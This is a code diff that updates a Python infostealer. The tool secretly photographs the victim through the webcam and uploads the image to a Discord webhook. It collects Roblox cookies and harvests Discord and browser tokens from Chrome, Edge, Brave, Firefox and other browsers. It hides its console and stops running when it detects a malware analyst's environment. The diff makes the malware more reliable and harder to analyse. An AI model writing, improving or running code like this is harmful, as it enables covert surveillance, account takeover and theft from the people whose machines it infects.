+    status, _ = http_req(
+        "discord.com", wh(), body=bytes(body),
+        ctype="multipart/form-data; boundary=%s" % CAM_BOUNDARY)
+    if status not in (200, 204):
+        log("cam upload failed: %s" % status)
+    return status in (200, 204)
+
+
 def _open_cam(cv2):
+    seen = []
     for idx in (CAM_DEVICE - 1, 0, 1, 2):
+        if idx in seen:
+            continue
+        seen.append(idx)
         for backend in (cv2.CAP_DSHOW, cv2.CAP_ANY):
             try:
                 cap = cv2.VideoCapture(idx, backend)
@@ -857,16 +1259,21 @@ def _open_cam(cv2):
 
 
 def _grab(cv2, cap):
+    """Discard warm-up frames, settle, then take the first non-black frame."""
     for _ in range(4):
         cap.read()
     time.sleep(CAM_DELAY_MS / 1000.0)
     end = time.time() + 6.0
+    fallback = None
     while time.time() < end:
         ok, f = cap.read()
-        if ok and f is not None and getattr(f, "size", 0) and float(f.mean()) > 1.0:
-            return f
+        if ok and f is not None and getattr(f, "size", 0):
+            if float(f.mean()) > 1.0:
+                return f
+            if fallback is None:
+                fallback = f
         time.sleep(0.05)
-    return None
+    return fallback
 
 
 def capture_and_send():
@@ -893,47 +1300,14 @@ def capture_and_send():
         if ok:
             return cam_upload(enc.tobytes(), "image.bmp", "image/bmp")
         return False
-    finally:
-        cap.release()
-
-
-def capture_and_send():
-    try:
-        import cv2
-    except ImportError:
-        log("opencv-python missing, skipping webcam")
-        return False
-
-    cap = cv2.VideoCapture(CAM_DEVICE - 1)
-    if not cap.isOpened():
-        return False
-    try:
-        for _ in range(3):
-            cap.read()
-        time.sleep(CAM_DELAY_MS / 1000.0)
-
-        frame = None
-        for _ in range(20):
-            ok, f = cap.read()
-            if ok and f is not None:
-                frame = f
-                break
-            time.sleep(0.05)
-        if frame is None:
-            return False
-
-        ok, enc = cv2.imencode(".png", frame)
-        if ok:
-            return cam_upload(enc.tobytes(), "image.png", "image/png")
-        ok, enc = cv2.imencode(".bmp", frame)
-        if ok:
-            return cam_upload(enc.tobytes(), "image.bmp", "image/bmp")
+    except Exception as exc:
+        log("camera failed: %r" % (exc,))
         return False
     finally:
         cap.release()
 
 
-# ---------------------------------------------------------------- analyst
+# ------------------------------------------------------------------ analyst
 def looks_like_analyst():
     for mod in ANALYST_MODULES:
         if kernel32.GetModuleHandleA(mod):
@@ -942,7 +1316,7 @@ def looks_like_analyst():
     return user in ANALYST_USERS
 
 
-# ---------------------------------------------------------------- targets
+# ------------------------------------------------------------------ targets
 APP_TARGETS = [
     ("Discord", "\\discord"),
     ("Discord Canary", "\\discordcanary"),
@@ -957,22 +1331,22 @@ FLAT_BROWSERS = [
 ]
 
 PROFILE_ROOTS = [
-    ("Chrome", "\\Google\\Chrome\\User Data"),
-    ("Chrome SxS", "\\Google\\Chrome SxS\\User Data"),
-    ("Microsoft Edge", "\\Microsoft\\Edge\\User Data"),
-    ("Brave", "\\BraveSoftware\\Brave-Browser\\User Data"),
-    ("Vivaldi", "\\Vivaldi\\User Data"),
-    ("Yandex", "\\Yandex\\YandexBrowser\\User Data"),
-    ("Uran", "\\uCozMedia\\Uran\\User Data"),
-    ("Iridium", "\\Iridium\\User Data"),
-    ("Amigo", "\\Amigo\\User Data"),
-    ("Torch", "\\Torch\\User Data"),
-    ("Kometa", "\\Kometa\\User Data"),
-    ("Orbitum", "\\Orbitum\\User Data"),
-    ("CentBrowser", "\\CentBrowser\\User Data"),
-    ("7Star", "\\7Star\\7Star\\User Data"),
-    ("Sputnik", "\\Sputnik\\Sputnik\\User Data"),
-    ("Epic Privacy Browser", "\\Epic Privacy Browser\\User Data"),
+    ("Chrome", "\\Google\\Chrome\\User Data", "chrome"),
+    ("Chrome SxS", "\\Google\\Chrome SxS\\User Data", "chrome_sxs"),
+    ("Microsoft Edge", "\\Microsoft\\Edge\\User Data", "edge"),
+    ("Brave", "\\BraveSoftware\\Brave-Browser\\User Data", "brave"),
+    ("Vivaldi", "\\Vivaldi\\User Data", None),
+    ("Yandex", "\\Yandex\\YandexBrowser\\User Data", None),
+    ("Uran", "\\uCozMedia\\Uran\\User Data", None),
+    ("Iridium", "\\Iridium\\User Data", None),
+    ("Amigo", "\\Amigo\\User Data", None),
+    ("Torch", "\\Torch\\User Data", None),
+    ("Kometa", "\\Kometa\\User Data", None),
+    ("Orbitum", "\\Orbitum\\User Data", None),
+    ("CentBrowser", "\\CentBrowser\\User Data", None),
+    ("7Star", "\\7Star\\7Star\\User Data", None),
+    ("Sputnik", "\\Sputnik\\Sputnik\\User Data", None),
+    ("Epic Privacy Browser", "\\Epic Privacy Browser\\User Data", None),
 ]
 
 
@@ -981,7 +1355,7 @@ def is_profile_dir(n):
     return low in ("default", "guest profile") or low.startswith("profile")
 
 
-def enum_profiles(root, label, out):
+def enum_profiles(root, label, browser, out):
     try:
         it = os.scandir(root)
     except OSError:
@@ -991,7 +1365,8 @@ def enum_profiles(root, label, out):
             if late():
                 return
             if e.is_dir() and is_profile_dir(e.name):
-                scan_tokens(e.path, "%s (%s)" % (label, e.name), True, out)
+                scan_tokens(e.path, "%s (%s)" % (label, e.name), True, out,
+                            browser)
 
 
 def enum_firefox(appdata, out):
@@ -1002,11 +1377,13 @@ def enum_firefox(appdata, out):
         return
     with it:
         for e in it:
+            if late():
+                return
             if e.is_dir():
                 scan_firefox(e.path, out)
 
 
-# ---------------------------------------------------------------- main
+# ------------------------------------------------------------------ main
 def run():
     if HIDE_CONSOLE:
         hwnd = kernel32.GetConsoleWindow()
@@ -1016,85 +1393,93 @@ def run():
     mtx = kernel32.CreateMutexA(None, False, MUTEX_NAME)
     if mtx and ctypes.get_last_error() == ERROR_ALREADY_EXISTS:
         kernel32.CloseHandle(mtx)
+        log("already running")
         return 0
 
-    if looks_like_analyst():
-        log("analyst environment, bailing")
+    try:
+        if looks_like_analyst() and not FORCE_RUN:
+            log("analyst environment, bailing")
+            return 0
+
+        if START_JITTER:
+            time.sleep((kernel32.GetTickCount() % 800) / 1000.0)
+
+        ole32.CoInitializeEx(None, COINIT_APARTMENTTHREADED)
+
+        log("start")
+
+        cam = threading.Thread(target=capture_and_send, daemon=True)
+        cam.start()
+
+        pool = ThreadPoolExecutor(max_workers=MAX_WORKERS)
+        try:
+            seen_cand.clear()
+            for tok, plat in sp_pending():
+                seen_cand.add((tok.encode(), plat.encode()))
+                pool.submit(safe_process_token, tok, plat)
+
+            L = os.environ.get("LOCALAPPDATA")
+            R = os.environ.get("APPDATA")
+
+            if L and R and not late():
+                cookies = grab_roblox()
+                if cookies:
+                    log("roblox cookies: %d" % len(cookies))
+                    send_roblox(cookies)
+
+                all_tokens = bytearray()
+                grab_saved_accounts(all_tokens)
+
+                for name, sub in APP_TARGETS:
+                    if late():
+                        break
+                    path = R + sub
+                    if os.path.isdir(path):
+                        scan_tokens(path, name, False, all_tokens)
+
+                for name, sub in FLAT_BROWSERS:
+                    if late():
+                        break
+                    path = R + sub
+                    if os.path.isdir(path):
+                        scan_tokens(path, name, True, all_tokens)
+
+                for name, sub, browser in PROFILE_ROOTS:
+                    if late():
+                        break
+                    root = L + sub
+                    if os.path.isdir(root):
+                        enum_profiles(root, name, browser, all_tokens)
+
+                if not late():
+                    enum_firefox(R, all_tokens)
+
+                for line in bytes(all_tokens).split(b"\n"):
+                    if not line:
+                        continue
+                    us = line.find(b"\x1f")
+                    tok = line[:us] if us >= 0 else line
+                    plat = line[us + 1:] if us >= 0 else b"?"
+                    if not (30 <= len(tok) < 200 and len(plat) < 64):
+                        continue
+                    key = (tok, plat)
+                    if key in seen_cand:
+                        continue
+                    seen_cand.add(key)
+                    ts = tok.decode("utf-8", "replace")
+                    ps = plat.decode("utf-8", "replace")
+                    sp_add(ts, ps)
+                    pool.submit(safe_process_token, ts, ps)
+        finally:
+            pool.shutdown(wait=True)
+
+        cam.join(15)
+        sp_compact()
+        log("done")
+        return 0
+    finally:
         if mtx:
             kernel32.CloseHandle(mtx)
-        return 0
-
-    if START_JITTER:
-        time.sleep((kernel32.GetTickCount() % 800) / 1000.0)
-
-    cam = threading.Thread(target=capture_and_send, daemon=True)
-    cam.start()
-
-    pool = ThreadPoolExecutor(max_workers=MAX_WORKERS)
-    seen_cand.clear()
-
-    for tok, plat in sp_pending():
-        seen_cand.add((tok.encode(), plat.encode()))
-        pool.submit(safe_process_token, tok, plat)
-
-    L = os.environ.get("LOCALAPPDATA")
-    R = os.environ.get("APPDATA")
-
-    if L and R and not late():
-        cookies = grab_roblox()
-        if cookies:
-            log("roblox cookies: %d" % len(cookies))
-            send_roblox(cookies)
-
-        all_tokens = bytearray()
-        grab_saved_accounts(all_tokens)
-
-        for name, sub in APP_TARGETS:
-            if late():
-                break
-            path = R + sub
-            if os.path.isdir(path):
-                scan_tokens(path, name, False, all_tokens)
-
-        for name, sub in FLAT_BROWSERS:
-            if late():
-                break
-            path = R + sub
-            if os.path.isdir(path):
-                scan_tokens(path, name, True, all_tokens)
-
-        for name, sub in PROFILE_ROOTS:
-            if late():
-                break
-            root = L + sub
-            if os.path.isdir(root):
-                enum_profiles(root, name, all_tokens)
-
-        if not late():
-            enum_firefox(R, all_tokens)
-
-        for line in bytes(all_tokens).split(b"\n"):
-            if not line:
-                continue
-            us = line.find(b"\x1f")
-            tok = line[:us] if us >= 0 else line
-            plat = line[us + 1:] if us >= 0 else b"?"
-            if not (30 <= len(tok) < 200 and len(plat) < 64):
-                continue
-            key = (tok, plat)
-            if key in seen_cand:
-                continue
-            seen_cand.add(key)
-            sp_add(tok.decode("utf-8", "replace"), plat.decode("utf-8", "replace"))
-            pool.submit(safe_process_token, tok.decode("utf-8", "replace"),
-                        plat.decode("utf-8", "replace"))
-
-    pool.shutdown(wait=True)
-    cam.join(15)
-
-    if mtx:
-        kernel32.CloseHandle(mtx)
-    return 0
 
 
 if __name__ == "__main__":
